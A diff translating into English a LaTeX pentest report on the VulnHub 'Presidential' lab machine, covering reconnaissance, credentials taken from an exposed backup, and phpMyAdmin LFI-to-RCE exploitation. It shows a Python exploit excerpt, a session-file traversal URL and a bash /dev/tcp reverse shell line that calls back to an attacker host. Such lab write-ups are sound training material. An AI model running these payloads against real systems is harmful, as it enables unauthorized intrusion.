@@ -1,11 +1,15 @@
 ---
+description: >-
+  Offensive security notes for Report 1 - Presidential LaTeX write-up,
+  with practical commands, exploitation workflow, validation steps, and
+  pentesting context.
 icon: file-lines
 layout:
   width: default
   title:
     visible: true
   description:
-    visible: true
+    visible: false
   tableOfContents:
     visible: true
   outline:
@@ -20,12 +24,12 @@ layout:
     visible: true
 ---
 
-# Rapport 1 - Presidential (compte-rendu) LaTeX
+# Report 1 - Presidential LaTeX Write-up
 
 {% hint style="warning" %}
-Voici un exemple de rapport professionnel technique, simulant que je travaille pour Orange Cyberdefense, portant sur une audit de l'environnement et de l'entreprise "[Presidential](../../writeups-ctf/vulnhub/linux-vulnhub/presidential-1-vulnhub-writeup.md)". Pour cette analyse, j'ai utilisé une machine préconfigurée VulnHub présentant des vulnérabilités web et des risques de dépassement de privilèges.
+Here is an example of a technical professional report, simulating that I work for Orange Cyberdefense, relating to an environmental and company audit "[Presidential](../../writeups-ctf/vulnhub/linux-vulnhub/presidential-1-vulnhub-writeup.md)". For this analysis, I used a pre-configured VulnHub machine with web vulnerabilities and privilege override risks.
 
-Le rapport a été rédigé à l'aide du logiciel [LaTeX](https://www.overleaf.com/), reconnu pour sa complexité technique mais aussi pour sa grande utilité et sa capacité à produire des rapports professionnels de qualité avec une grande liberté de personnalisation. Ci-dessous, vous trouverez le code LaTeX ainsi que le fichier PDF illustrant cet exemple.
+The report was written using the [LaTeX](https://www.overleaf.com/) software, recognized for its technical complexity but also for its great usefulness and its ability to produce professional quality reports with great freedom of customization. Below you will find the LaTeX code and the PDF file illustrating this example.
 {% endhint %}
 
 {% file src="../../.gitbook/assets/presidential.pdf" %}
@@ -34,27 +38,27 @@ Le rapport a été rédigé à l'aide du logiciel [LaTeX](https://www.overleaf.c
 
 <details>
 
-<summary>Mise en place de l'environnement pour générer des fichiers PDF à partir de LaTeX :</summary>
+<summary>Setting up the environment to generate PDF files from LaTeX:</summary>
 
-1. Vérifiez l'application par défaut pour les fichiers PDF :
+1. Check the default application for PDF files:
 
 ```bash
 xdg-mime query default application/pdf
 ```
 
-2. Définissez l'application par défaut comme Zathura pour les fichiers PDF :
+2. Set the default app as Zathura for PDF files:
 
 ```bash
 xdg-mime default zathura.desktop application/pdf
 ```
 
-3. Créez le fichier .tex pour votre document :
+3. Create the.tex file for your document:
 
 ```bash
 touch presidential.tex
 ```
 
-4. Compilez le document :
+4. Compile the document:
 
 ```bash
 latexmk -pdf presidential.tex -pvc
@@ -69,52 +73,52 @@ latexmk -pdf presidential.tex -pvc
 \documentclass[a4paper]{article}
 
 % Packages
-\usepackage[utf8]{inputenc} % Encodage du texte en UTF-8
-\usepackage[spanish]{babel} % Langue espagnole
-\usepackage[margin=2cm, top=2cm, includefoot]{geometry} % Mise en page
-\usepackage{graphicx} % Pour inclure des images
-\usepackage[table,xcdraw]{xcolor} % Couleurs
-\usepackage{tikz,lipsum,lmodern} % Dessins
-\usepackage[most]{tcolorbox} % Encadrés personnalisés
-\usepackage{fancyhdr} % En-têtes et pieds de page
-\usepackage[hidelinks]{hyperref} % Liens hypertexte
-\usepackage{setspace} % Espace entre les lignes
-\usepackage{listings} % Affichage de code source
-\setstretch{1.2} % Espacement des lignes
-\usepackage{parskip} % Espacement des paragraphes
-\setlength{\parindent}{0pt} % Pas d'indentation des paragraphes
-\setlength{\parskip}{0.8em plus 0.5em minus 0.2em} % Espacement des paragraphes
-\setlength{\parfillskip}{\parindent plus 1fill} % Justification du texte
-\usepackage[figurename=Capture]{caption} % Nom des figures en espagnol
-\usepackage{ragged2e} % Justification du texte
+\usepackage[utf8]{inputenc} % Encode your text in UTF-8
+\usepackage[english]{babel} % English language
+\usepackage[margin=2cm, top=2cm, includefoot]{geometry} % Page layout
+\usepackage{graphicx} % To include images
+\usepackage[table,xcdraw]{xcolor} % Colors
+\usepackage{tikz,lipsum,lmodern} % Drawings
+\usepackage[most]{tcolorbox} % Custom boxes
+\usepackage{fancyhdr} % Headers and footers
+\usepackage[hidelinks]{hyperref} % Hyperlinks
+\usepackage{setspace} % Space between lines
+\usepackage{listings} % Source code display
+\setstretch{1.2} % Line spacing
+\usepackage{parskip} % Paragraph spacing
+\setlength{\parindent}{0pt} % No paragraph indentation
+\setlength{\parskip}{0.8em plus 0.5em minus 0.2em} % Paragraph spacing
+\setlength{\parfillskip}{\parindent plus 1fill} % Text justification
+\usepackage[figurename=Figure]{caption} % Figure label
+\usepackage{ragged2e} % Text justification
 
 % Variables
 \newcommand{\logoPortada}{Images/vulnhub.png}
 \newcommand{\machineName}{Presidential: 1}
 \newcommand{\logoMachine}{Images/casablanca.jpg}
-\newcommand{\startDate}{21 Février 2024}
+\newcommand{\startDate}{February 21, 2024}
 \newcommand{\logoCompany}{Images/orange-company.png}
 \newcommand{\logoPlatform}{Images/platform-vulnhub.png}
 
-% Couleurs
+% Colors
 \definecolor{bluePortada}{HTML}{146c8a}
 
-% Personnalisation des titres
-\addto\captionsspanish{\renewcommand{\contentsname}{Sommaire}}
+% Title customization
+\addto\captionsenglish{\renewcommand{\contentsname}{Contents}}
 
-% En-têtes et pieds de page
+% Headers and footers
 \setlength{\headheight}{40.2pt}
 \pagestyle{fancy}
 \fancyhf{}
-\lhead{\includegraphics[width=4cm]{\logoCompany}} % Logo de l'entreprise à gauche de l'en-tête
-\rhead{\includegraphics[height=1.2cm]{\logoPlatform}} % Logo de la plateforme à droite de l'en-tête
-\renewcommand{\headrulewidth}{3pt} % Épaisseur de la ligne d'en-tête
-\renewcommand{\headrule}{\hbox to\headwidth{\color{orange}\leaders\hrule height \headrulewidth\hfill}} % Couleur de la ligne d'en-tête
+\lhead{\includegraphics[width=4cm]{\logoCompany}} % Company logo to the left of the header
+\rhead{\includegraphics[height=1.2cm]{\logoPlatform}} % Platform logo to the right of the header
+\renewcommand{\headrulewidth}{3pt} % Header line width
+\renewcommand{\headrule}{\hbox to\headwidth{\color{orange}\leaders\hrule height \headrulewidth\hfill}} % Header line color
 
-% Configuration des légendes de code source
+% Configuring source code captions
 \renewcommand{\lstlistingname}{Code}
 
-% Styles de code source
+% Source code styles
 \definecolor{codegreen}{rgb}{0,0.6,0}
 \definecolor{codegray}{rgb}{0.5,0.5,0.5}
 \definecolor{codepurple}{rgb}{0.58,0,0.82}
@@ -130,17 +134,17 @@ latexmk -pdf presidential.tex -pvc
   leftrule=12mm,
   fonttitle=\bfseries,
   coltitle=blue!75!black,
-  title=Definicion,
+  title=Definition,
   attach title to upper=\par,
 }
 
 \lstdefinestyle{mystyle}{
     backgroundcolor=\color{backcolour},   
-    commentstyle=\color{codegreen}, % Couleur des commentaires
-    keywordstyle=\color{magenta}, % Couleur des mots-clés
-    numberstyle=\tiny\color{codegray}, % Style des numéros de ligne
-    stringstyle=\color{codepurple}, % Couleur des chaînes de caractères
-    basicstyle=\ttfamily\footnotesize, % Style de base du texte
+    commentstyle=\color{codegreen}, % Comment color
+    keywordstyle=\color{magenta}, % Keyword color
+    numberstyle=\tiny\color{codegray}, % Line number style
+    stringstyle=\color{codepurple}, % String color
+    basicstyle=\ttfamily\footnotesize, % Base text style
     breakatwhitespace=false,         
     breaklines=true,                 
     captionpos=b,                    
@@ -153,43 +157,43 @@ latexmk -pdf presidential.tex -pvc
     tabsize=2
 }
 
-\lstset{style=mystyle} % Configuration globale du style de code
+\lstset{style=mystyle} % Global code style configuration
 
-% Début du document
+% Start of document
 \begin{document}
-\cfoot{\thepage} % Bas de page avec le numéro de page
-  \begin{titlepage} % Page de titre
+\cfoot{\thepage} % Footer with page number
+  \begin{titlepage} % Title page
       \centering
-      \includegraphics[width=0.5\textwidth]{\logoPortada}\par\vspace{1cm} % Logo de la page de titre
-      {\scshape\LARGE \textbf{Rapport Technique}\par\vspace{0.4cm}} % Titre du rapport
-    {\Huge\textcolor{bluePortada}{\textbf{Machine \machineName}}} % Nom de la machine
+      \includegraphics[width=0.5\textwidth]{\logoPortada}\par\vspace{1cm} % Title page logo
+{\scshape\LARGE \textbf{Technical Report}\par\vspace{0.4cm}} % Report title
+{\Huge\textcolor{bluePortada}{\textbf{Machine \machineName}}} % Name of the machine
       \vfill
-      \includegraphics[width=\textwidth, height=10cm, keepaspectratio]{\logoMachine} % Image de la machine
+\includegraphics[width=\textwidth, height=10cm, keepaspectratio]{\logoMachine} % Machine image
       \vfill
-  \begin{tcolorbox}[colback=red!5!white,colframe=red!75!black] % Encadré de confidentialité
+\begin{tcolorbox}[colback=red!5!white,colframe=red!75!black] % Privacy box
     \centering
-    Ce document est confidentiel et contient des informations sensibles. \\ Il ne devrait pas être imprimé ou partagé avec des tiers.
+This document is confidential and contains sensitive information. \\ It should not be printed or shared with third parties.
   \end{tcolorbox}
   \vfill
-  {\large \startDate\par} % Date du rapport
+{\large \startDate\par} % Report date
   \vfill
   \end{titlepage}
 % ------------------------------------------------------------------
-% Début de la table des matières
+% Start of table of contents
 \clearpage
-\tableofcontents % Table des matières
+\tableofcontents % Table of contents
 \clearpage
 
-\section{Antécédents}
-Ce document présente les résultats obtenus lors de la phase d'audit réalisée sur la machine \textbf{\machineName}, énumérant tous les vecteurs d'attaque trouvés ainsi que l'exploitation réalisée pour chacun d'entre eux.
+\section{Background}
+This document presents the results obtained during the audit phase carried out on the machine \textbf{\machineName}, listing all the attack vectors found as well as the exploitation carried out for each of them.
 
-Cette machine a été téléchargée à partir de la plateforme \href{https://www.vulnhub.com/}{\textbf{\color{bluePortada}Vulnhub}}, une plateforme d'entraînement et de pratique pour les personnes intéressées par la sécurité informatique et le hacking éthique. Ci-dessous, le lien de téléchargement de cette machine est fourni :
+This machine was downloaded from the \href{https://www.vulnhub.com/}{\textbf{\color{bluePortada}Vulnhub}} platform, a training and practice platform for people interested in computer security and ethical hacking. Below the download link of this machine is provided:
 
 \vspace{0.2cm}
 
 \begin{tcolorbox}[enhanced,attach boxed title to top center={yshift=-3mm,yshifttext=-1mm},
 colback=orange!5!,colframe=orange!75!black,colbacktitle=orange!80!black,
-title=Direction URL,fonttitle=\bfseries,
+title=Target URL,fonttitle=\bfseries,
 boxed title style={size=small,colframe=black!50!orange} ]
 \centering
 \href{https://www.vulnhub.com/entry/presidential-1,500/}{\textbf{\color{black}https://www.vulnhub.com/entry/presidential-1,500}}
@@ -202,60 +206,60 @@ boxed title style={size=small,colframe=black!50!orange} ]
 \centering
 \setlength{\fboxrule}{1pt}
 \fbox{\includegraphics[width=\textwidth]{Images/presidential-image.png}}
-\caption{Page d'accueil du service web de la machine}
+\caption{Machine web service home page}
 \end{figure}
 \vspace{1cm}
-\section {Objectifs}
-Les objectifs de cet audit de sécurité visent à identifier d'éventuelles vulnérabilités et faiblesses sur la machine \textbf{\color{bluePortada}\machineName}, dans le but de garantir l'intégrité et la confidentialité des informations qui y sont stockées.
+\section {Objectives}
+The objectives of this security audit are to identify possible vulnerabilities and weaknesses on the machine \textbf{\color{bluePortada}\machineName}, with the aim of guaranteeing the integrity and confidentiality of the information stored there.
 
-Dans cette optique, une analyse exhaustive de tous les services détectés exposés sur ce serveur a été réalisée, recueillant des informations détaillées sur ceux présentant un risque potentiel du point de vue de la sécurité.
+With this in mind, an exhaustive analysis of all detected services exposed on this server was carried out, collecting detailed information on those presenting a potential risk from a security point of view.
 \clearpage
 
-\subsection{Portée}
+\subsection{Scope}
 
-Les objectifs à atteindre pour cette audit sont présentés ci-dessous :
-
-\begin{itemize}
-\item Identifier les ports et services vulnérables.
-\item Exploiter les vulnérabilités identifiées.
-\item Obtenir l'accès au serveur en exploitant les services vulnérables identifiés.
-\item Énumérer les voies potentielles pour élever les privilèges dans le système une fois qu'il a été compromis.
-\end{itemize}
-
-\subsection{Obstacles et limitations}
-
-Pendant le processus d'audit, il est strictement interdit d'effectuer l'une des activités suivantes :
+The objectives to be achieved for this audit are presented below:
 
 \begin{itemize}
-\item Effectuer des tâches pouvant entraîner un \textbf{déni de service} ou affecter la disponibilité des services exposés.
-\item Supprimer des fichiers résidents sur le serveur une fois qu'il a été compromis.
+\item Identify vulnerable ports and services.
+\item Exploit identified vulnerabilities.
+\item Obtain access to the server by exploiting the identified vulnerable services.
+\item List potential avenues for escalating privileges in the system once it has been compromised.
 \end{itemize}
 
-\subsection{Résumé général}
+\subsection{Constraints and Limitations}
 
-Cette audit a révélé de nombreuses failles de sécurité importantes mettant en péril l'intégrité et la confidentialité des informations hébergées sur le serveur. De l'exposition de fichiers de sauvegarde sensibles à l'exploitation de vulnérabilités critiques dans PhpMyAdmin, le serveur s'est avéré vulnérable à diverses attaques.
+During the audit process, it is strictly prohibited to perform any of the following activities:
 
-L'identification de sous-domaines, l'énumération de services exposés et l'exploitation de panneaux d'authentification faibles ont été des points d'entrée clés pour les attaques menées lors de cet audit.
+\begin{itemize}
+\item Perform tasks that may result in a \textbf{denial of service} or affect the availability of exposed services.
+\item Delete resident files on the server once it has been compromised.
+\end{itemize}
 
-Il est essentiel de prendre des mesures immédiates pour remédier à ces vulnérabilités et atténuer les risques de sécurité. Il est fortement recommandé de mettre à jour PhpMyAdmin vers la dernière version et de mettre en œuvre des mesures de sécurité supplémentaires telles que la restriction d'accès aux fichiers sensibles et la mise en place de filtres d'entrée appropriés dans les applications Web exposées.
+\subsection{General summary}
 
-En résumé, cet audit souligne l'importance de maintenir une posture proactive en matière de sécurité des systèmes, en effectuant des audits périodiques, en appliquant des correctifs de sécurité et en suivant les bonnes pratiques de cybersécurité pour protéger les actifs numériques d'une organisation.
+This audit revealed numerous significant security vulnerabilities jeopardizing the integrity and confidentiality of information hosted on the server. From exposing sensitive backup files to exploiting critical vulnerabilities in phpMyAdmin, the server has been found to be vulnerable to various attacks.
+
+Identifying subdomains, enumerating exposed services, and exploiting weak authentication panels were key entry points for attacks conducted during this audit.
+
+It is essential to take immediate action to address these vulnerabilities and mitigate security risks. It is strongly recommended to update phpMyAdmin to the latest version and implement additional security measures such as restricting access to sensitive files and implementing appropriate input filters in exposed web applications.
+
+In summary, this audit highlights the importance of maintaining a proactive systems security posture, by conducting periodic audits, applying security patches, and following cybersecurity best practices to protect an organization's digital assets.
 
 \clearpage
 \section{Reconnaissance}
-\subsection{Énumération des services exposés}
-Ci-dessous, vous trouverez une preuve des ports et services identifiés lors de la reconnaissance effectuée avec l'outil \textbf{nmap} :
+\subsection{Enumeration of exposed services}
+Below you will find proof of the ports and services identified during the reconnaissance carried out with the \textbf{nmap} tool:
 \vspace{0.3cm}
 
 \begin{figure}[h]
 \centering
 \setlength{\fboxrule}{1pt}
 \fbox{\includegraphics[width=\textwidth]{Images/ports.png}}
-\caption{Énumération des ports avec nmap}
+\caption{Port enumeration with nmap}
 \end{figure}
 
 \vspace{0.3cm}
-Dans ce cas, deux ports actifs ont été identifiés utilisant le protocole TCP :
+In this case, two active ports have been identified using the TCP protocol:
 
 \vspace{0.5cm}
 \centering
@@ -272,27 +276,27 @@ Dans ce cas, deux ports actifs ont été identifiés utilisant le protocole TCP 
 \vspace{0.5cm}
 \justifying
 
-De même, aucun port exposé via d'autres protocoles n'a été trouvé, donc l'évaluation des ports identifiés lors du premier balayage est priorisée.
+Likewise, no ports exposed via other protocols were found, so evaluation of ports identified in the first scan is prioritized.
 
 \clearpage
-\subsection{Énumération des serveurs web}
+\subsection{Enumeration of web servers}
 
-Ci-dessous sont présentés les résultats obtenus avec l'outil \textbf{WhatWeb}, un outil de reconnaissance web utilisé pour identifier les technologies web spécifiques utilisées sur un site web, après avoir effectué une reconnaissance sur le service HTTP fonctionnant sur le port 80.
+Below are the results obtained with the \textbf{WhatWeb} tool, a web reconnaissance tool used to identify specific web technologies used on a website, after performing reconnaissance on the HTTP service running on port 80.
 
 \begin{figure}[h]
 \centering
 \setlength{\fboxrule}{1pt}
 \makebox[\textwidth]{\fbox{\includegraphics[width=0.90\paperwidth]{Images/whatweb.png}}}
-\caption{Énumération du service HTTP sur le port 80}
+\caption{Enumeration of HTTP service on port 80}
 \end{figure}
 
-Les résultats obtenus permettent d'identifier les versions de certaines des technologies existantes :
+The results obtained make it possible to identify the versions of some of the existing technologies:
 
 \vspace{0.4cm}
 
 \centering
 \begin{tabular}{ c | c }
-\textbf{Technologie} & \textbf{Version} \\
+\textbf{Technology} & \textbf{Version} \\
 \hline
 PHP & 5.5.38 \\
 Apache & 2.4.6
@@ -301,56 +305,56 @@ Apache & 2.4.6
 
 \justifying
 
-Parmi les informations fournies, il est également possible d'identifier 2 adresses e-mail, qui pourraient être utilisées dans le cadre d'attaques de \textbf{Phishing} :
+Among the information provided, it is also possible to identify 2 email addresses, which could be used in \textbf{phishing} attacks:
 
 \vspace{0.3cm}
 \begin{center}
 \texttt{contact@example.com} \qquad \texttt{contact@votenow.local}
 \end{center}
 
-Le \textbf{Phishing} est un type d'attaque informatique utilisé pour tromper les individus et obtenir des informations confidentielles telles que des mots de passe, des informations bancaires ou des détails de cartes de crédit. L'attaque est menée par l'envoi de courriers électroniques frauduleux ou de messages texte qui semblent légitimes et qui demandent au destinataire de fournir des informations personnelles et confidentielles.
+\textbf{phishing} is a type of computer attack used to trick individuals into obtaining confidential information such as passwords, banking information or credit card details. The attack is carried out by sending fraudulent emails or text messages that appear legitimate and ask the recipient to provide personal and confidential information.
 
-De plus, il a également été possible d'identifier la version de \textbf{Centos} qui est active grâce à une reconnaissance exhaustive réalisée sur le service web avec l'outil \textbf{wig}.
+In addition, it was also possible to identify the version of \textbf{Centos} that is active thanks to an exhaustive recognition carried out on the web service with the \textbf{wig} tool.
 
 \begin{figure}[h]
 \centering
 \setlength{\fboxrule}{1pt}
 \fbox{\includegraphics[width=\textwidth]{Images/wig-results.png}}
-\caption{Énumération du service HTTP sur le port 80}
+\caption{Enumeration of HTTP service on port 80}
 \end{figure}
 \clearpage
 
-\subsection{Énumération des sous-domaines}
-Une fois le domaine '\textbf{votenow.local}' identifié grâce aux e-mails, une attaque par force brute a été réalisée sur le domaine principal dans le but d'identifier des sous-domaines valides.
+\subsection{Enumeration of subdomains}
+Once the domain '\textbf{votenow.local}' was identified through the emails, a brute force attack was carried out on the main domain with the aim of identifying valid subdomains.
 
-Après avoir terminé l'attaque par force brute, voici les résultats obtenus :
+After completing the brute force attack, these are the results obtained:
 
 \begin{figure}[h]
 \centering
 \setlength{\fboxrule}{1pt}
 \fbox{\includegraphics[width=\textwidth]{Images/subdomain.png}}
-\caption{Sous-domaines identifiés avec Gobuster}
+\caption{Subdomains identified with Gobuster}
 \label{fig:identifiedSubdomains}
 \end{figure}
 
 \vspace{0.3cm}
-Le sous-domaine '\textbf{datasafe.votenow.local}' a été identifié comme étant un sous-domaine valide. Ce sous-domaine a joué un rôle crucial dans l'audit, car c'est à travers celui-ci que l'accès au système a été obtenu en exploitant une vulnérabilité présente dans \textbf{PhpMyAdmin}.
+The subdomain '\textbf{datasafe.votenow.local}' has been identified as a valid subdomain. This subdomain played a crucial role in the audit, as it was through it that access to the system was gained by exploiting a vulnerability present in \textbf{phpMyAdmin}.
 
-Il est à noter que pour que ces domaines et sous-domaines soient accessibles, il a été nécessaire d'ajouter le contenu suivant dans le fichier '\textbf{/etc/hosts}':
+Please note that for these domains and subdomains to be accessible, it was necessary to add the following content to the '\textbf{/etc/hosts}' file:
 
 \begin{figure}[h]
 \centering
 \setlength{\fboxrule}{1pt}
 \fbox{\includegraphics[width=0.8\textwidth]{Images/virtualHosting.png}}
-\caption{Contenu du fichier /etc/hosts}
+\caption{Contents of /etc/hosts file}
 \end{figure}
 \vspace{0.3cm}
-Ceci est dû à l'application de la technique du '\textbf{Virtual Hosting}', une technique utilisée sur les serveurs web pour héberger plusieurs sites web sur une seule machine physique. Le fichier '\textbf{/etc/hosts}' est utilisé pour associer le nom de domaine de chaque site web à l'adresse IP du serveur.
+This is due to the application of '\textbf{virtual hosting}', a technique used on web servers to host multiple websites on a single physical machine. The '\textbf{/etc/hosts}' file is used to associate each website's domain name with the server's IP address.
 
-En l'absence de cette association, le serveur web ne pourra pas déterminer le site web correct à servir, ce qui se traduira par une erreur ou l'affichage d'un site web incorrect.
+In the absence of this association, the web server will not be able to determine the correct website to serve, resulting in an error or display of an incorrect website.
 \clearpage
-\subsection{Énumération des panneaux d'authentification}
-Une fois le sous-domaine '\textbf{datasafe.votenow.local}' découvert, tel qu'illustré dans l'image \ref{fig:identifiedSubdomains} à la page \pageref{fig:identifiedSubdomains}, le panneau d'authentification suivant de \textbf{PhpMyAdmin} a été trouvé :
+\subsection{Enumeration of authentication panels}
+Once the subdomain '\textbf{datasafe.votenow.local}' was discovered, as shown in the image \ref{fig:identifiedSubdomains} on page \pageref{fig:identifiedSubdomains}, the following authentication panel of \textbf{phpMyAdmin} was found:
 
 \vspace{0.3cm}
 
@@ -358,45 +362,45 @@ Une fois le sous-domaine '\textbf{datasafe.votenow.local}' découvert, tel qu'il
 \centering
 \setlength{\fboxrule}{1pt}
 \fbox{\includegraphics[width=\textwidth]{Images/PhpMyAdmin.png}}
-\caption{Panneau d'authentification de PhpMyAdmin}
+\caption{phpMyAdmin authentication panel}
 \label{fig:PhpMyAdmin}
 \end{figure}
 
-\section{Identification et exploitation de vulnérabilités}
-\subsection{Exposition d'un fichier de sauvegarde}
+\section{Vulnerability Identification and Exploitation}
+\subsection{Exposing a backup file}
 
-Au cours d'une phase de reconnaissance avec l'outil \textbf{gobuster}, un outil en ligne de commande open-source utilisé pour rechercher et énumérer les ressources web sur des serveurs et des sites web, un fichier de sauvegarde exposé a été identifié sur le serveur :
+During a reconnaissance phase with the \textbf{gobuster} tool, an open-source command-line tool used to search and enumerate web resources on servers and websites, an exposed backup file was identified on the server:
 
 \begin{figure}[h]
 \centering
 \setlength{\fboxrule}{1pt}
 \fbox{\includegraphics[width=\textwidth]{Images/BackUp.png}}
-\caption{Fichier de sauvegarde exposé sur le serveur}
+\caption{Backup file exposed on server}
 \end{figure}
 
 \clearpage
 
-Ce fichier a été téléchargé dans le but de vérifier s'il contenait des informations sensibles qui pourraient représenter un risque du point de vue de la sécurité. À ce stade, il a été déterminé que le fichier contenait les informations privilégiées suivantes :
+This file was uploaded to check whether it contained sensitive information that could pose a security risk. At this point, it was determined that the file contained the following privileged information:
 
 \begin{figure}[h]
 \centering
 \setlength{\fboxrule}{1pt}
 \fbox{\includegraphics[width=\textwidth]{Images/credentials.png}}
-\caption{Contenu du fichier BackUp des identifiants}
+\caption{Contents of the credentials BackUp file}
 \end{figure}
 
-Ces identifiants correspondent aux identifiants d'accès à la base de données, lesquels ont permis, en raison d'une réutilisation de nom d'utilisateur et de mot de passe, d'accéder à \textbf{PhpMyAdmin} tel que représenté sur l'image \ref{fig:PhpMyAdmin} à la page \pageref{fig:PhpMyAdmin}.
+These identifiers correspond to the database access identifiers, which allowed, due to a reuse of username and password, to access \textbf{phpMyAdmin} as represented in the image \ref{fig:phpMyAdmin} on the page \pageref{fig:phpMyAdmin}.
 \vspace{0.3cm}
 \begin{figure}[h]
 \centering
 \setlength{\fboxrule}{1pt}
 \fbox{\includegraphics[width=\textwidth]{Images/phpmyadminIN.png}}
-\caption{Connexion à l'interface de contrôle PhpMyAdmin}
+\caption{Connection to the phpMyAdmin control interface}
 \end{figure}
 
 \clearpage
-\subsection{Exploitation de PhpMyAdmin}
-Une fois connecté à \textbf{PhpMyAdmin}, il a été possible d'identifier la version actuellement utilisée :
+\subsection{phpMyAdmin Exploitation}
+Once logged into \textbf{phpMyAdmin}, it was possible to identify the version currently in use:
 
 \vspace{0.3cm}
 
@@ -404,28 +408,28 @@ Une fois connecté à \textbf{PhpMyAdmin}, il a été possible d'identifier la v
 \centering
 \setlength{\fboxrule}{1pt}
 \fbox{\includegraphics[width=0.67\textwidth]{Images/versionPhpMyAdmin.png}}
-\caption {Version utilisée de PhpMyAdmin}
+\caption {Used version of phpMyAdmin}
 \end{figure}
 
 \vspace{0.3cm}
-Cette version correspond à une \textbf{ancienne version} de PhpMyAdmin, exposant ainsi plusieurs \textbf{vulnérabilités critiques} identifiées :
+This version corresponds to an \textbf{old version} of phpMyAdmin, thus exposing several identified \textbf{critical vulnerabilities}:
 
 \begin{figure}[h]
 \centering
 \setlength{\fboxrule}{1pt}
 \fbox{\includegraphics[width=\textwidth]{Images/searchExploit.png}}
-\caption {Vulnérabilités pour la version de PhpMyAdmin utilisée}
+\caption {Vulnerabilities for the version of phpMyAdmin used}
 \end{figure}
 
 
 \clearpage
-Parmi elles, l'une peut permettre à un attaquant malveillant d'\textbf{exécuter du code à distance} sur le serveur.
+Among them, one can allow a malicious attacker to \textbf{execute code remotely} on the server.
 
-À suivre, voici le script en Python3 qui a été utilisé pour exécuter des commandes à distance sur le serveur :
+To follow, here is the Python3 script that was used to execute remote commands on the server:
 
 \vspace{0.3cm}
 
-\begin{lstlisting}[language=Python, caption=Exploit para la version vunlerable de PhpMyAdmin]
+\begin{lstlisting}[language=Python, caption=Exploit for the vulnerable phpMyAdmin version]
 #!/usr/bin/python3
 
 import re, requests, sys
@@ -479,87 +483,87 @@ if s != None:
 \end{lstlisting}
 
 \clearpage
-Une fois que l'exécution et l'injection d'une commande permettant d'entrer dans le système a été réalisée, l'accès au serveur a été obtenu :
+Once the execution and injection of a command allowing entry into the system has been carried out, access to the server has been obtained:
 
 \begin{figure}[h]
 \centering
 \setlength{\fboxrule}{1pt}
 \fbox{\includegraphics[width=0.85\textwidth]{Images/rce.png}}
-\caption {Obtention d'accès au serveur via l'exploitation de PhpMyAdmin}
+\caption {Obtaining access to the server through exploitation of phpMyAdmin}
 \end{figure}
 
-Dans ce cas, une commande est exécutée via '\textbf{curl}', interprétant un script en Bash qui contient le contenu suivant :
+In this case, a command is executed via '\textbf{curl}', interpreting a Bash script that contains the following content:
 
 \vspace{0.3cm}
-\begin{lstlisting}[language=Bash, caption=Script en Bash responsable de l'établissement de la connexion]
+\begin{lstlisting}[language=Bash, caption=Bash script responsible for establishing the connection]
 bash -i >& /dev/tcp/192.168.71.128/443 0>&1
 \end{lstlisting}
 
-Ce script est hébergé sur le serveur de l'attaquant, évitant ainsi de laisser des fichiers résiduels sur le serveur cible. Une fois la commande exécutée, l'attaquant obtient l'accès au serveur, ayant le contrôle de la machine dans ce cas, en tant qu'utilisateur '\textbf{apache}'.
+This script is hosted on the attacker's server, thus avoiding leaving residual files on the target server. Once the command is executed, the attacker gains access to the server, having control of the machine in this case, as user '\textbf{apache}'.
 
-Comme on peut le voir dans le script, essentiellement ce qui se passe est que le script exploite une vulnérabilité de type \textbf{LFI} présente dans cette version de PhpMyAdmin pour obtenir l'exécution à distance de commandes :
+As can be seen in the script, essentially what is happening is that the script exploits a \textbf{LFI} vulnerability present in this version of phpMyAdmin to achieve remote execution of commands:
 
 \vspace{0.3cm}
-\begin{lstlisting}[language=Python, caption=Extrait du code correspondant à l'exploitation de la LFI]
+\begin{lstlisting}[language=Python, caption=Code snippet related to LFI exploitation]
 session_id = cookies.get_dict()['phpMyAdmin']
 url3 = url + "/index.php?target=db_sql.php%253f/../../../../../../../../var/lib/php/session/sess_{}".format(session_id)
 r = requests.get(url3, cookies = cookies)
 \end{lstlisting}
 \vspace{0.3cm}
 \begin{definicion}
-  LFI (Local File Inclusion) est une vulnérabilité de sécurité dans les applications web qui permet à un attaquant d'accéder à des fichiers locaux du serveur en incluant des fichiers locaux dans une page web.
+LFI (Local File Inclusion) is a security vulnerability in web applications that allows an attacker to access local files on the server by including local files in a web page.
 \end{definicion}
 \clearpage
 
-À travers la LFI, on obtient des informations sur une ressource PHP qui stocke des sessions, représentant des informations liées aux différentes sessions actives du côté des utilisateurs.
+Through the LFI, we obtain information about a PHP resource that stores sessions, representing information related to the different active sessions on the users' side.
 
-En exploitant cette lecture et la session utilisateur propre, on utilise une \textbf{requête SQL} pour insérer une requête contenant du code PHP, visible depuis les fichiers de session de l'utilisateur via la LFI. Cela conduit donc à une exécution de commandes à distance, car le code PHP n'est pas interprété par le serveur.
+By exploiting this reading and the own user session, we use a \textbf{SQL query} to insert a query containing PHP code, visible from the user's session files via the LFI. This therefore leads to remote command execution, because the PHP code is not interpreted by the server.
 
-\section{Escalade de privilèges}
-Une fois que tout le système est compromis, l'objectif principal sera désormais d'obtenir les privilèges les plus élevés possibles sur le serveur. Dans le but d'augmenter nos permissions et d'obtenir un plus grand contrôle et accès à tous les services exposés.
-\subsection{Migration vers l'utilisateur Administrateur}
-Sur le serveur, il existe un utilisateur Administrateur qui semble bien configuré car nous avons un \textbf{accès restreint} depuis l'utilisateur apache.
+\section{Privilege Escalation}
+Once the entire system is compromised, the main goal will now be to gain the highest possible privileges on the server. With the aim of increasing our permissions and obtaining greater control and access to all exposed services.
+\subsection{Migrating to the Administrator user}
+On the server, there is an Administrator user which seems well configured because we have \textbf{restricted access} from the apache user.
 \begin{figure}[h]
 \centering
 \setlength{\fboxrule}{1pt}
 \fbox{\includegraphics[width=0.85\textwidth]{Images/directori-admin.png}}
-\caption {Accès refusé au répertoire personnel de l'Admin}
+\caption {Access denied to Admin home directory}
 \end{figure}
 
-Cependant, dans la base de données précédemment compromis, un mot de passe hashé apparaît avec le même nom d'utilisateur que celui de cet utilisateur. La réutilisation de mots de passe pour un utilisateur est quelque chose de critique et dans ce cas, cela entraînerait une migration directe de l'utilisateur.
+However, in the previously compromised database, a hashed password appears with the same username as that user. Reusing passwords for a user is something critical and in this case it would result in direct migration of the user.
 \vspace{0.3cm}
 \begin{figure}[h]
 \centering
 \setlength{\fboxrule}{1pt}
 \fbox{\includegraphics[width=\textwidth]{Images/hash-password.png}}
-\caption {Mot de passe hashé stocké dans la base de données de l'utilisateur admin}
+\caption {Hashed password stored in the admin user database}
 \end{figure}
 \clearpage
-\subsection{Craquage du mot de passe hashé exposé de l'utilisateur admin}
